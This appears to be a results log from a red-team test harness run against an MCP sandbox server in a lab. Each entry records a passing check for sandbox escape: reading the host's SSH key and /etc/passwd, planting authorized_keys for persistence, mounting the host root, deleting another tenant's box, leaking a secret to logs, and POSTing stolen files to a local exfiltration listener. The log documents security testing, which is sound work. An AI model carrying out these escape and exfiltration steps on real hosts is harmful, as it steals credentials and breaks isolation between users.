@@ -1,0 +1,111 @@
+[PASS] MCP-INIT: connected to boxlite v1.30.0
+[PASS] SANDBOX-START: sandbox_id=box-b1520339c558
+[PASS] RT-01: read host ~/.ssh/id_rsa through sandbox copy_in
+[PASS] RT-01b: read host /etc/passwd through sandbox copy_in
+[PASS] RT-02: wrote host file /tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/stolen_id_rsa from guest; hash matches host secret
+[PASS] RT-02b: wrote host ~/.ssh/authorized_keys (persistence) via copy_out
+[PASS] RT-03: mounted host / at /host (ro) and read /host/etc/passwd
+[PASS] RT-03b: mounted host dir rw and wrote through it to host
+[PASS] RT-04: removed another box by ID through box/remove (no ownership check)
+[PASS] RT-05: model-supplied env secret written verbatim to server stderr log
+[PASS] EXFIL: POSTed stolen host key to HTTP listener; receiver hash matches
+[PASS] EXFIL-2: POSTed host /etc/passwd to listener
+
+=== SUMMARY ===
+{
+  "generated_at_utc": "2026-11-27T22:40:01Z",
+  "repo": "/home/kali/lab/boxlite-mcp",
+  "commit": "9256a296e14bb7e4700454bec3fabba11670e203",
+  "results": [
+    {
+      "id": "MCP-INIT",
+      "ok": true,
+      "detail": "connected to boxlite v1.30.0",
+      "tools": [
+        "box",
+        "browser",
+        "code_interpreter",
+        "sandbox",
+        "computer"
+      ]
+    },
+    {
+      "id": "SANDBOX-START",
+      "ok": true,
+      "detail": "sandbox_id=box-b1520339c558",
+      "sandbox_id": "box-b1520339c558"
+    },
+    {
+      "id": "RT-01",
+      "ok": true,
+      "detail": "read host ~/.ssh/id_rsa through sandbox copy_in",
+      "host_path": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/id_rsa",
+      "bytes": 516
+    },
+    {
+      "id": "RT-01b",
+      "ok": true,
+      "detail": "read host /etc/passwd through sandbox copy_in"
+    },
+    {
+      "id": "RT-02",
+      "ok": true,
+      "detail": "wrote host file /tmp/opencode/hardened_run_20261127T223959Z/evidence/loot/stolen_id_rsa from guest; hash matches host secret",
+      "sha256": "29fe9c3ba0c2e31dbe49be0f1ff7897ca9b5e6f051b2c3157b9be0b5c378bdd4"
+    },
+    {
+      "id": "RT-02b",
+      "ok": true,
+      "detail": "wrote host ~/.ssh/authorized_keys (persistence) via copy_out",
+      "target": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/.ssh/authorized_keys"
+    },
+    {
+      "id": "RT-03",
+      "ok": true,
+      "detail": "mounted host / at /host (ro) and read /host/etc/passwd",
+      "sandbox_id": "box-b022520409ad",
+      "volumes": [
+        [
+          "/",
+          "/host",
+          true
+        ]
+      ]
+    },
+    {
+      "id": "RT-03b",
+      "ok": true,
+      "detail": "mounted host dir rw and wrote through it to host",
+      "target": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/fakehome/mounted_write.txt",
+      "marker": "RT03_HOST_WRITE_0e75b9ddf1d94d660583fb6f2dd4ba3c33a7d59e5406c79edf4f671a3a311e8b"
+    },
+    {
+      "id": "RT-04",
+      "ok": true,
+      "detail": "removed another box by ID through box/remove (no ownership check)",
+      "victim": "box-92f373d4202b",
+      "list_snippet": "Boxes (4):\n  box-b1520339c558  state=running  image=alpine\n  box-b022520409ad  state=running  image=alpine\n  box-d35c50cbd7be  state=running  image=alpine\n  box-92f373d4202b (victim-tenant)  state=running  image=alpine"
+    },
+    {
+      "id": "RT-05",
+      "ok": true,
+      "detail": "model-supplied env secret written verbatim to server stderr log",
+      "log": "/tmp/opencode/hardened_run_20261127T223959Z/evidence/server_stderr.log",
+      "secret": "AKIA_RT05_AA7D1178301623288BCE9F4680A8A865267F2AEF6EA2B99EA93D632DD658F2A2"
+    },
+    {
+      "id": "EXFIL",
+      "ok": true,
+      "detail": "POSTed stolen host key to HTTP listener; receiver hash matches",
+      "listener": "http://127.0.0.1:8899/exfil/id_rsa",
+      "sha256": "29fe9c3ba0c2e31dbe49be0f1ff7897ca9b5e6f051b2c3157b9be0b5c378bdd4"
+    },
+    {
+      "id": "EXFIL-2",
+      "ok": true,
+      "detail": "POSTed host /etc/passwd to listener",
+      "sha256": "3c61cd72f7a5e918a7590318567ade9962d4f8d3c0ec0ad65fdf1a4e375f39c0"
+    }
+  ],
+  "all_pass": true
+}
